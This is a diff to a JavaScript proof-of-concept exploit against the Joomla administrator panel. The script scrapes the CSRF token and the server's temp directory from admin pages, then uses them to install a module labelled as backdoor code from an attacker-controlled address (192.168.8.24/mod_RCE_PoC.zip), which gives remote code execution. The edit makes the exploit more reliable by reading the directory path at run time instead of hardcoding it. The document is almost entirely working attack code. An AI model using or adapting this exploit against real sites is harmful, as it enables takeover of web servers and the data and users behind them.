@@ -21,27 +21,29 @@ async function startPoc() {
 }
 // STEP 3 - EXECUTE PAYLOAD (HIGH-LEVEL OVERVIEW)
 async function executePayload() {
-  // GET TOKENS (CSRF)
-  return await getTokens(joomlaUriPathDashboard)
+  // GET TOKENS (CSRF, DIRECTORY PATH)
+  return await getTokens(joomlaUriPathInstallModule)
     .then(result => {
       displayLogMsg('CSRF token: ' + csrfToken);
+      displayLogMsg('Directory path: ' + directoryPathTemp);
       // INSTALL MODULE WITH BACKDOOR CODE
-      installJoomlaModule(moduleUri, csrfToken);
+      installJoomlaModule(moduleUri, csrfToken, directoryPathTemp);
     });
 }
 async function getTokens(inputUri) {
   return await getReponseBody(inputUri)
     .then(responseBody => {
       csrfToken = responseBody.match(/"csrf.token":"([^"]*?)"/)[1];
+      directoryPathTemp = responseBody.match(/class="form-control"\s+value="([^"]*?)"/)[1];
     });
 }
 async function getReponseBody(inputUri) {
   return await fetch(inputUri)
     .then(response => response.text());
 }
-async function installJoomlaModule(inputModuleUri, inputCsrfToken) {
+async function installJoomlaModule(inputModuleUri, inputCsrfToken, inputDirectoryPathTemp) {
   const requestBodyData = new URLSearchParams({
-    'install_directory': joomlaDirectoryPathTemp,
+    'install_directory': inputDirectoryPathTemp,
     'install_url': inputModuleUri,
     'installtype': 'url',
     'task': 'install.install',
@@ -59,7 +61,6 @@ async function installJoomlaModule(inputModuleUri, inputCsrfToken) {
 }
 // HARDCODED VALUES
 const moduleUri = 'http://192.168.8.24/mod_RCE_PoC.zip';      // !!! CHANGE THIS !!!
-const joomlaDirectoryPathTemp = '/var/www/html/joomla/tmp';   // !!! CHANGE THIS !!!
 const joomlaUriPathWebRoot = '/';                             // !!! CHANGE THIS !!!
 const joomlaUriPathInstallModule = joomlaUriPathWebRoot + 'administrator/index.php?option=com_installer&view=install';
 const joomlaUriPathDashboard = joomlaUriPathWebRoot + 'administrator/index.php';
